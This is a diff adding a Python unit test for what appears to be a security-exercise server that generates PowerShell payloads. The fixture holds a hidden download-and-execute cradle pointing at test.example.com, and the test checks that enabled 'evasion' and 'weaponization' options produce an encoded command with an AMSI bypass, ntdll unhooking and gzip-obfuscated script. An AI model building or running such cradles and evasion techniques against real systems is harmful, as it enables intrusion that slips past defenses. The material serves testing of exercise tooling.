@@ -906,6 +906,90 @@ class FacilitatorTests(unittest.TestCase):
                     server._weapon_flags = saved_wp
                     server._difficulty = 'normal'
 
+    def test_enc_cradle_with_partial_evasion_and_weapon(self):
+        """The -enc cradle path works with amsi+cradle+strings+unhook+mitigation (no ETW, no LOLBin)."""
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            index_html = (
+                '<script>\n'
+                'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://test.example.com/ttx/stage1.ps1 -useb | iex"`;\n'
+                '</script>\n'
+            )
+            (root / 'index.html').write_text(index_html)
+            script_dir = root / 'rmm' / 'alpha'
+            script_dir.mkdir(parents=True)
+            original = (
+                '$Url = "$Base/rmm/alpha/p.exe"\n'
+                'Invoke-WebRequest -Uri $Url -OutFile $File -UseBasicParsing\n'
+                'Start-Process \'powershell.exe\' -WindowStyle Hidden -ArgumentList "-File x"\n'
+            )
+            (script_dir / 'install.ps1').write_text(original)
+            saved_ev = dict(server._evasion_flags)
+            saved_wp = dict(server._weapon_flags)
+            with patch.object(server, 'ROOT', root), \
+                 patch.object(server, '_difficulty', 'normal'):
+                server._evasion_flags = {'amsi': False, 'etw': False, 'cradle': False, 'strings': False}
+                server._weapon_flags = {'unhook': False, 'mitigation': False, 'lolbin': False}
+                httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
+                thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+                thread.start()
+                try:
+                    base_url = f'http://127.0.0.1:{httpd.server_port}'
+                    for route, payload in [
+                        ('/api/difficulty', {'mode': 'extra-hard'}),
+                        ('/api/evasion', {'flags': {'amsi': True, 'cradle': True, 'strings': True}}),
+                        ('/api/weaponization', {'flags': {'unhook': True, 'mitigation': True}}),
+                    ]:
+                        body = json.dumps(payload).encode()
+                        req = Request(base_url + route, data=body,
+                                      headers={'Content-Type': 'application/json'})
+                        with urlopen(req) as response:
+                            data = json.load(response)
+                        self.assertTrue(data['ok'])
+
+                    # Cradle should use -enc (not -c) since evasion is active
+                    html = (root / 'index.html').read_text()
+                    m = re.search(r'let PAYLOAD_COMMAND = `([^`]+)`;', html)
+                    self.assertIsNotNone(m, "PAYLOAD_COMMAND not found in index.html")
+                    payload_cmd = m.group(1)
+                    self.assertIn('-enc ', payload_cmd)
+                    self.assertNotIn('mshta', payload_cmd)
+
+                    # Decode the -enc base64 and verify it's valid
+                    enc_match = re.search(r'-enc\s+(\S+)', payload_cmd)
+                    self.assertIsNotNone(enc_match)
+                    decoded = base64.b64decode(enc_match.group(1)).decode('utf-16-le')
+                    # Must contain AMSI bypass
+                    self.assertIn('msiInit', decoded)
+                    # Must contain TLS 1.2 fix
+                    self.assertIn('Tls12', decoded)
+                    # Must contain obfuscated cradle (scriptblock::Create)
+                    self.assertIn('scriptblock', decoded)
+                    self.assertIn('Create', decoded)
+                    # Must contain the stage1.ps1 URL
+                    self.assertIn('http://test.example.com/ttx/stage1.ps1', decoded)
+
+                    # Script body is compressed (extra-hard), verify via decompression
+                    result = (script_dir / 'install.ps1').read_text()
+                    # Headers stay outside the compressed blob
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('Start-ProtectedProcess', result)
+                    self.assertIn('GZipStream', result)
+                    # Extract and decompress the base64 blob
+                    b64_chunks = re.findall(r"\+='([^']+)'", result)
+                    import gzip
+                    blob = base64.b64decode(''.join(b64_chunks))
+                    body = gzip.decompress(blob).decode('utf-8')
+                    # Should use variable method invocation, not broken .(format)(args)
+                    self.assertIn('$_wc.$_df(', body)
+                    self.assertNotIn(").('", body)
+                finally:
+                    httpd.shutdown()
+                    httpd.server_close()
+                    server._evasion_flags = saved_ev
+                    server._weapon_flags = saved_wp
+                    server._difficulty = 'normal'
+
     def test_cors_preflight(self):
         """OPTIONS requests return CORS headers for the in-page console."""
         with tempfile.TemporaryDirectory() as temporary:
